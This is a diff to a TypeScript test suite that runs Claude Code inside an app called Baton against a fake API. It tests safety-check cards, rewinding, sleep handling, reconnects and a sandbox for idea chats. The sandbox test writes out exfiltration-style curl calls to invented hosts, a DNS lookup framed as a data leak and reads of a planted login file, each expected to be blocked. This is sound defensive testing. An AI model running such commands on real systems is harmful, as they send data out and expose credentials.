@@ -1,15 +1,15 @@
 // The real Claude Code of this Mac in Baton, in a synthetic home and against a pretend API. It uses no login, no network and no quota, and shows
 // whether Claude Code still does what Baton relies on, for example after one of its updates. Not part of test.sh, because it needs Claude Code.
 // Usage: bun run tests/real-claude.ts [part of a name …]
-import { existsSync, readdirSync, readFileSync, statSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, readdirSync, readFileSync, statSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { startApi } from "./fake-api.ts";
-import { S, call, data, down, home, items, th, until, up } from "./harness.ts";
+import { S, call, data, down, events, extra, home, items, th, until, up } from "./harness.ts";
 
 const claude = Bun.which("claude");
 if (!claude) throw new Error("Claude Code is not installed on this Mac");
-const api = startApi(),
-  only = process.argv.slice(2);
+let api = startApi();
+const only = process.argv.slice(2);
 // Never the Keychain of this Mac: a "security" that knows nothing comes first in the path. The questions about capacity go to the scripted agent,
 // because without a subscription Claude Code says that nobody is signed in.
 writeFileSync(join(home, "security"), "#!/bin/sh\nexit 44\n", { mode: 0o755 });
@@ -24,6 +24,18 @@ writeFileSync(
   ].join("\n") + "\n",
   { mode: 0o755 },
 );
+
+// The simulated wake has an owner present even when the real Mac is idle.
+Object.assign(extra, {
+  BATON_SLEEP_ONLINE: "1",
+  BATON_SLEEP_SETTLE_MS: "100",
+  BATON_SLEEP_LID_CLOSED: "1",
+  BATON_AWAY: "0",
+  BATON_CLAUDE_PROBE: api.url,
+  BATON_CLAUDE_PROBE_MS: "400",
+  BATON_CLAUDE_PROBE_TTL_MS: "0",
+  BATON_CLAUDE_SILENCE_MS: "600",
+});
 
 let bad = 0;
 const ok = (what: string, v: unknown, more: unknown = "") => {
@@ -96,6 +108,63 @@ const parts: Record<string, () => Promise<void>> = {
       await tools(v),
     );
   },
+  "a safety check stops a message": async () => {
+    const stop = (u: string) => until(() => S.get(u)?.pending.find((p: any) => p.type === "flag"), 20_000),
+      pick = (u: string, p: any, choice: string) => call("answer", { uid: u, id: p.id, answer: { choice } }),
+      sent = () => api.seen.at(-1)!,
+      clean = () => /opus-5-6/.test(sent().model) && !sent().texts.join("\n").includes("flagme"),
+      u = await start("claude-1", "First.", { model: "opus" });
+    await answer(u);
+    await call("send", { uid: u, text: "flagme, please" });
+    const p = await stop(u);
+    ok("it asks, and names both models", p.title.startsWith("Opus 5.6 did not") && p.choices[1]?.label === "Go on with Opus 5", p);
+    ok("the words come back", (await pick(u, p, "rewrite")).text === "flagme, please");
+    ok("they are gone from the conversation", !JSON.stringify(await items(u)).includes("flagme"), await items(u));
+    ok("written anew, it goes on with the same model", (await tell(u, "Second, better.")) === "Read: Second, better." && clean(), sent());
+
+    const good = join(th, "good.txt"),
+      bad_ = join(th, "bad.txt");
+    writeFileSync(good, "plain words\n");
+    writeFileSync(bad_, "flagme words\n");
+    await call("send", { uid: u, text: `Look.\n${step("Read", { file_path: good })}\n${step("Read", { file_path: bad_ })}` });
+    const q = await stop(u);
+    ok("a step: the card names it", q.title.includes("bad.txt") && !q.title.includes("good.txt"), q);
+    const back = await pick(u, q, "rewrite");
+    ok(
+      "a message to go on with stands ready",
+      back.text.startsWith("Go on, but without the last step") && back.text.includes("bad.txt"),
+      back,
+    );
+    await tell(u, back.text);
+    ok("what was done before it is still known, and the step is not", sent().texts.join("\n").includes("Look.") && clean(), sent());
+
+    await call("send", { uid: u, text: "flagme, and stop" });
+    await stop(u);
+    await call("interrupt", { uid: u });
+    await free(u);
+    ok("Stop closes the card", !S.get(u).pending.length, S.get(u).pending);
+
+    const v = await start("claude-1", "flagme at once", { model: "opus" });
+    ok("the first message of a session comes back too", (await pick(v, await stop(v), "rewrite")).text === "flagme at once");
+    ok("and is left out by Claude Code itself", (await tell(v, "At once, better.")) === "Read: At once, better." && clean(), sent());
+    await call("send", { uid: v, text: "flagme once more" });
+    await pick(v, await stop(v), "switch");
+    await until(() => S.get(v)?.model === "claude-opus-5", 20_000);
+    await free(v);
+    ok("the other model only by choice", sent().model === "claude-opus-5" && sent().texts.at(-1)!.includes("flagme once more"), sent());
+    await call("release", { uid: v });
+    await tell(v, "Still there?");
+    ok("and it stays after a sleep", sent().model === "claude-opus-5" && !S.get(v).pending.length, sent());
+
+    const kid = await start("claude-1", "flagme for a helper", { model: "opus", lead: u, nick: "a9" });
+    await answer(kid);
+    const note = (await items(kid)).find((i) => i.k === "note" && i.level === "warn");
+    ok(
+      "a helper goes on by itself, and says so",
+      sent().model === "claude-opus-5" && note?.text.endsWith("Opus 5 goes on from here"),
+      note,
+    );
+  },
   "going back to an earlier message": async () => {
     const f = join(th, "note.txt"),
       u = await start("claude-1", `First.\n${step("Write", { file_path: f, content: "one\n" })}`);
@@ -112,16 +181,42 @@ const parts: Record<string, () => Promise<void>> = {
     );
     await call("rewindFiles", { uid: u, item: second.id, dry: false });
     ok("the file is as it was before the second message", readFileSync(f, "utf8") === "one\n", readFileSync(f, "utf8"));
-    const b = await call("backTo", { uid: u, item: second.id }),
-      said = await tell(b.uid, "Another way."),
-      last = api.seen.at(-1)!.texts.join("\n");
-    ok("the message can be written anew", b.text.startsWith("Second.") && said === "Read: Another way.", [b, said]);
-    ok("the copy knows the first message and nothing after it", last.includes("First.") && !/Second\.|Third\./.test(last), last);
+    const b = await call("backTo", { uid: u, item: second.id });
+    ok("rewinds in place under the same session ID", b.uid === u && b.text.startsWith("Second."), b);
     ok(
-      "the old session is as it was",
-      (await items(u)).some((i) => i.text?.startsWith("Third.")),
-      "",
+      "hides rewound messages immediately before sending",
+      (await items(u)).every((i) => !/Second\.|Third\./.test(i.text || "")),
+      await items(u),
     );
+    // Changing effort / hibernating before sending must NOT lose the rewind or fail with "session id not found".
+    await call("configure", { uid: u, set: { effort: "high" } });
+    await call("release", { uid: u });
+    const said = await tell(u, "Another way."),
+      last = api.seen.at(-1)!.texts.join("\n");
+    ok("the message can be written anew after release/configure", said === "Read: Another way.", [b, said]);
+    ok("the rewound session knows the first message and nothing after it", last.includes("First.") && !/Second\.|Third\./.test(last), last);
+    // Normal resume after release still follows the rewound branch.
+    await call("release", { uid: u });
+    const afterResume = await tell(u, "And one more."),
+      lastAfter = api.seen.at(-1)!.texts.join("\n");
+    ok(
+      "subsequent normal resume follows the rewound branch",
+      afterResume === "Read: And one more." && lastAfter.includes("Another way.") && !/Second\.|Third\./.test(lastAfter),
+      lastAfter,
+    );
+    // Going back to message #1 on Claude starts a fresh session and moves the old one to Baton's trash.
+    const first = (await items(u)).find((i) => i.k === "user" && i.text.startsWith("First.")),
+      m1 = await call("backTo", { uid: u, item: first.id });
+    ok("message #1 replaces with a fresh session and trashes the old one", m1.uid !== u && m1.replaced && !!m1.trashed, m1);
+    await call("release", { uid: m1.uid });
+    const freshSaid = await tell(m1.uid, "Fresh start.");
+    ok("fresh replacement session sends cleanly even after release", freshSaid === "Read: Fresh start.", freshSaid);
+    // Ordinary branch without immediate prompt also survives release before its first message.
+    const br = await call("branch", { uid: m1.uid });
+    await call("release", { uid: br });
+    await call("send", { uid: br, text: "Branched after hibernate." });
+    const brSaid = await answer(br, 2);
+    ok("ordinary branch sends cleanly even after release before first message", brSaid === "Read: Branched after hibernate.", brSaid);
   },
   "a command in the background": async () => {
     const u = await start(
@@ -137,6 +232,42 @@ const parts: Record<string, () => Promise<void>> = {
     await call("jobStop", { uid: u, id: j.id });
     await until(() => !S.get(u)?.jobs?.some((x: any) => x.id === j.id), 9000);
     ok("it can be stopped alone", true);
+  },
+  "a command that ends in the closed Mac": async () => {
+    const sleep = () => events.filter((e) => e.t === "sleep").at(-1)?.state,
+      item = (u: string) => sleep()?.items.find((i: any) => i.uid === u),
+      u = await start(
+        "claude-1",
+        `Leave it running.\n${step("Bash", { command: "sleep 5; echo over", description: "Short run", run_in_background: true })}`,
+        { access: "full" },
+      );
+    await answer(u);
+    await until(() => S.get(u)?.jobs?.length, 9000);
+    await call("sleepStart", {});
+    await until(() => sleep()?.phase === "ready", 20_000);
+    ok("the sheet says that it stands still", item(u)?.state === "standby" && item(u)?.jobs?.length === 1, item(u));
+    await call("systemEvent", { kind: "sleep" });
+    const words = async () => (await items(u)).filter((i) => i.k === "text" && !i.partial).length,
+      before = await words();
+    await until(() => item(u)?.needsResume, 20_000);
+    await free(u);
+    await Bun.sleep(1500); // what Claude Code still had to say would be there by now
+    ok(
+      "Claude Code wakes the agent, and Baton holds it at once",
+      (await words()) === before && S.get(u)?.status === "idle",
+      await items(u),
+    );
+    ok("it is still safe to close", sleep()?.phase === "ready", sleep());
+    await call("systemEvent", { kind: "wake" });
+    await until(() => sleep()?.phase === "returned", 20_000);
+    await until(() => item(u)?.state === "done", 30_000);
+    const last = api.seen.at(-1)!.texts.join("\n");
+    ok(
+      "opened again it goes on, and knows of the command and of the sleep",
+      /The Mac slept for/.test(last) && /have ended meanwhile[^]*sleep 5; echo over|have ended meanwhile[^]*Short run/.test(last),
+      last,
+    );
+    await call("sleepDismiss");
   },
   "a question before a command": async () => {
     const u = await start("claude-1", `Make a file.\n${step("Bash", { command: "touch asked.txt", description: "Make" })}`, {
@@ -243,6 +374,89 @@ const parts: Record<string, () => Promise<void>> = {
     ok("zero traces of the phrase remain anywhere on disk (including baton.db-wal and ~/.claude)", hits.length === 0, hits);
     ok("DATA/private is completely wiped", !existsSync(join(data, "private")), "");
   },
+  "a conversation about an idea looks things up": async () => {
+    const get = (url: string) => step("WebFetch", { url, prompt: "What is there?" }),
+      sh = (command: string) => step("Bash", { command, description: "Try" }),
+      curl = (host: string) => sh(`curl -sS -m 5 'http://${host}/?q=what-it-read'`),
+      idea = async (text: string) => {
+        await call("ideaPour", { text });
+        for (const t = Date.now(); Date.now() - t < 20_000; await Bun.sleep(100)) {
+          const { list, pours } = await call("ideas"),
+            p = pours.find((x: any) => x.text === text && x.state === "waiting" && !x.busy);
+          if (p) await call("ideaAsIs", { id: p.id });
+          const i = list.find((x: any) => x.words.some((w: any) => w.text === text));
+          if (i) return i.id as string;
+        }
+        throw new Error("no entry");
+      },
+      /** What the last step has brought, and the cards that came up on the way, each answered with "choice". */
+      ask = async (u: string, line: string, choice = "deny") => {
+        const n = (await tools(u)).length,
+          cards: string[] = [];
+        await call("send", { uid: u, text: `Look.\n${line}` });
+        for (const t = Date.now(); Date.now() - t < 15_000; await Bun.sleep(50)) {
+          const p = S.get(u)?.pending?.[0];
+          if (p) {
+            cards.push(p.tool);
+            await call("answer", { uid: u, id: p.id, answer: { choice } });
+            await until(() => !S.get(u)?.pending?.length, 9000);
+          }
+          const x = (await tools(u))[n];
+          if (x && x.status !== "run" && S.get(u)?.status === "idle") return { cards, out: String(x.out || "") };
+        }
+        throw new Error(`no end: ${line} ${S.get(u)?.status} ${JSON.stringify((await items(u)).slice(-4)).slice(0, 1500)}`);
+      };
+    // As if the owner had once allowed a site in Claude Code itself, which opens it to commands too.
+    mkdirSync(join(home, ".claude"), { recursive: true });
+    const own = join(home, ".claude/settings.json"),
+      before = existsSync(own) ? readFileSync(own, "utf8") : "";
+    // The real preflight for these invented .invalid names goes to api.anthropic.com even when the API is a local fake.
+    writeFileSync(
+      own,
+      JSON.stringify({
+        ...JSON.parse(before || "{}"),
+        skipWebFetchPreflight: true,
+        permissions: { allow: ["WebFetch(domain:own.invalid)"] },
+      }),
+    );
+    writeFileSync(join(th, "mine.txt"), "MY NOTE\n");
+    mkdirSync(join(home, ".codex"), { recursive: true });
+    writeFileSync(join(home, ".codex/probe.txt"), "A LOGIN\n");
+    await call("prefs", { ideaWeb: { on: true, sites: ["listed.invalid"] } });
+    const u = (await call("ideaTalk", { id: await idea("Look at the sky"), account: "claude-1" })) as string;
+    await answer(u);
+    let r = await ask(u, get("https://listed.invalid/page"));
+    ok("a site of the list is read without a question", !r.cards.length && /ENOTFOUND/.test(r.out), r);
+    r = await ask(u, get("https://www.listed.invalid/page"));
+    ok("also with www", !r.cards.length && /ENOTFOUND/.test(r.out), r);
+    for (const host of ["other.invalid", "sub.listed.invalid", "listed.invalid.other.invalid"]) {
+      r = await ask(u, get(`https://${host}/`));
+      ok(`${host} still asks`, r.cards.length === 1 && !/ENOTFOUND/.test(r.out), r);
+    }
+    r = await ask(u, step("WebSearch", { query: "sky" }));
+    ok("searching asks nothing", !r.cards.length, r);
+    for (const host of ["listed.invalid", "own.invalid", "other.invalid"]) {
+      r = await ask(u, curl(host), "allow");
+      ok(`a command does not reach ${host}, also after a yes`, /host is on the deny list/.test(r.out), r);
+    }
+    r = await ask(u, sh(`python3 -c "import socket; socket.getaddrinfo('example.com', 80)" 2>&1 | tail -1`), "allow");
+    ok("nor does it get to ask for a name, which would carry words out too", /gaierror/.test(r.out), r);
+    r = await ask(u, sh(`cat ${JSON.stringify(join(th, "mine.txt"))}`));
+    ok("a file of the owner can be read", !r.cards.length && r.out.includes("MY NOTE"), r);
+    r = await ask(u, sh(`cat ${JSON.stringify(join(home, ".codex/probe.txt"))} ${JSON.stringify(join(data, "core.json"))}; true`));
+    ok("logins and Baton's own data cannot", !/A LOGIN|"port"/.test(r.out) && /not permitted/.test(r.out), r);
+    writeFileSync(join(S.get(u).cwd, "here.txt"), "IN ITS FOLDER\n");
+    r = await ask(u, sh("cat here.txt; touch new.txt; ls"));
+    ok("its own folder can be read and not written", r.out.includes("IN ITS FOLDER") && !existsSync(join(S.get(u).cwd, "new.txt")), r);
+    await call("prefs", { ideaWeb: { on: false, sites: ["listed.invalid"] } });
+    const v = (await call("ideaTalk", { id: await idea("Look at the sea"), account: "claude-1" })) as string;
+    await answer(v);
+    r = await ask(v, get("https://listed.invalid/page"));
+    ok("switched off, every site asks", r.cards.length === 1, r);
+    r = await ask(v, step("WebSearch", { query: "sea" }));
+    ok("and so does searching", r.cards.length === 1, r);
+    writeFileSync(own, before || "{}");
+  },
   "a summary by hand": async () => {
     const u = await start("claude-1", "Remember the number 41.");
     await answer(u);
@@ -253,6 +467,110 @@ const parts: Record<string, () => Promise<void>> = {
     await tell(u, "What is open?");
     const last = api.seen.at(-1)!.texts.join("\n");
     ok("the conversation goes on from the summary", last.includes("the grid is open") && last.includes("What is open?"), last);
+  },
+  "Claude reconnects": async () => {
+    const port = Number(new URL(api.url).port);
+    // With BATON_TEST_LONG_OUTAGE=1, leave the API down past Claude Code's default ten retries.
+    const attempt = process.env.BATON_TEST_LONG_OUTAGE ? 11 : 1;
+    let u: string;
+    await api.stop();
+    try {
+      u = await start("claude-1", "Once only.");
+      await until(() => S.get(u)?.statusText?.includes(`retry ${attempt}/36`), attempt === 1 ? 10_000 : 300_000);
+      ok("the same turn is still working", S.get(u)?.status === "working");
+    } finally {
+      api = startApi(port);
+    }
+    ok("Claude answers when the API comes back", (await answer(u)) === "Read: Once only.");
+    ok("one prompt and one answer", api.seen.length === 1 && (await items(u)).filter((i) => i.k === "user").length === 1);
+    const v = await start("claude-2", "Start here.", { cwd: "", private: true });
+    await answer(v);
+    await api.stop();
+    try {
+      await call("send", { uid: v, text: "Stop here." });
+      await until(() => S.get(v)?.statusText?.includes("retry 1/36"));
+      await call("interrupt", { uid: v });
+      await free(v);
+    } finally {
+      api = startApi(port);
+    }
+    await Bun.sleep(1000); // past the first retry
+    ok("Stop cancels the outstanding request", !api.seen.length && S.get(v)?.status === "idle");
+    await tell(v, "Next.");
+    // Claude Code can combine consecutive user messages into one block.
+    ok("only the new request went out", api.seen.length === 1 && api.seen[0].texts.some((s) => s.includes("Next.")));
+    await call("privateEnd", { uid: v });
+
+    // Read-only Idea chats also get the 36-retry cap, report silent blackholes before TCP timeout, and Update the entry fails fast.
+    await call("ideaPour", { text: "Idea under outage" });
+    let ideaId = "";
+    for (const t = Date.now(); Date.now() - t < 20_000; await Bun.sleep(50)) {
+      const { list, pours } = await call("ideas"),
+        p = pours.find((x: any) => x.text === "Idea under outage" && x.state === "waiting" && !x.busy);
+      if (p) await call("ideaAsIs", { id: p.id });
+      const i = list.find((x: any) => x.words.some((w: any) => w.text === "Idea under outage"));
+      if (i) {
+        ideaId = i.id;
+        break;
+      }
+    }
+    ok("created an idea for reconnect test", !!ideaId);
+    const ideaChat = (await call("ideaTalk", { id: ideaId, account: "claude-1" })) as string;
+    await answer(ideaChat);
+    await tell(ideaChat, "Keep it concise.");
+    await api.stop();
+    try {
+      await call("send", { uid: ideaChat, text: "After outage." });
+      await until(() => S.get(ideaChat)?.statusText?.includes("retry 1/36"), 10_000);
+      ok("read-only Idea chat uses the 36-retry cap", S.get(ideaChat)?.status === "working");
+      const t0 = Date.now(),
+        err = await call("ideaRewrite", { id: ideaId }).then(
+          () => "",
+          (e: any) => String(e.message || e),
+        );
+      ok("Update the entry fails fast during an outage", /Couldn’t reach Claude/.test(err) && Date.now() - t0 < 5000, [
+        err,
+        Date.now() - t0,
+      ]);
+      const entry = (await call("ideas")).list.find((x: any) => x.id === ideaId);
+      ok("entry is not left busy after failed update", !entry?.busy, entry);
+    } finally {
+      api = startApi(port);
+    }
+    ok("Idea chat answers once the API returns", (await answer(ideaChat, 3)) === "Read: After outage.");
+
+    // A silent blackhole (accepts TCP, never replies) surfaces "Couldn’t reach Claude" well before OS TCP timeout.
+    await api.stop();
+    const hold: any[] = [];
+    const blackhole = Bun.listen({
+      hostname: "127.0.0.1",
+      port,
+      socket: {
+        open(s) {
+          hold.push(s);
+        },
+        data() {},
+      },
+    });
+    try {
+      await call("send", { uid: ideaChat, text: "Into blackhole." });
+      await until(() => S.get(ideaChat)?.statusText === "Couldn’t reach Claude · waiting to retry", 5000);
+      ok("silent hang reports unreachable before Claude's own TCP timeout", true);
+      await call("interrupt", { uid: ideaChat });
+      await free(ideaChat);
+    } finally {
+      for (const s of hold)
+        try {
+          s.end();
+        } catch {}
+      blackhole.stop(true);
+      api = startApi(port);
+    }
+  },
+  "Claude returns usage limits to Baton": async () => {
+    const u = await start("claude-work", "Session limit test.");
+    await until(() => S.get(u)?.status === "idle" || S.get(u)?.statusText?.includes("retry"));
+    ok("the request ends without waiting for the reset", S.get(u).statusText === "Usage limit reached", S.get(u).statusText);
   },
 };
 try {
